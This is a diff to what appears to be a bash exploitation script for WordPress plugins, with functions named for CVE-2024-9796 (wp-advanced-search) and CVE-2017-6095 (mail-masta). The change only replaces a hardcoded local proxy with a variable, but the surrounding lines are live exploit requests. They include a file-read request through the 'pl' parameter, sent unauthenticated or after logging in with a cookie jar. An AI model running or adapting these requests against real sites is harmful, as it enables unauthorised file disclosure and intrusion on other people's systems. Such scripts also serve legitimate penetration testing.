@@ -300,7 +300,7 @@ perform_cve_2024_9796() {
     e=""
     local url="$target_url/wp-content/plugins/wp-advanced-search/class.inc/autocompletion/autocompletion-PHP5.5.php" 
     curl -v "$url?q=$q&f=$f&t=$t&type=$type&e=$e" \
-        --proxy localhost:8080
+        $proxy_option
 
 }
 
@@ -431,10 +431,10 @@ perform_cve_2017_6095() {
     pl=$(urlencode "$target_file")
     if [[ -z $username ]] && [[ -z $password ]]; then
         echo "username or password is not set, using unauthenticated access"
-        curl -s "$target_url/wp-content/plugins/mail-masta/inc/lists/csvexport.php?pl=$pl&list_id=$list_id" --proxy localhost:8080 
+        curl -s "$target_url/wp-content/plugins/mail-masta/inc/lists/csvexport.php?pl=$pl&list_id=$list_id" $proxy_option
     else
         login_wp
-        curl -b "$cookie_jar" -c "$cookie_jar" "$target_url/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=$pl" --proxy localhost:8080 \
+        curl -b "$cookie_jar" -c "$cookie_jar" "$target_url/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=$pl" $proxy_option \
             -d "camp_id=$list_id"
     fi
     popd || return 1
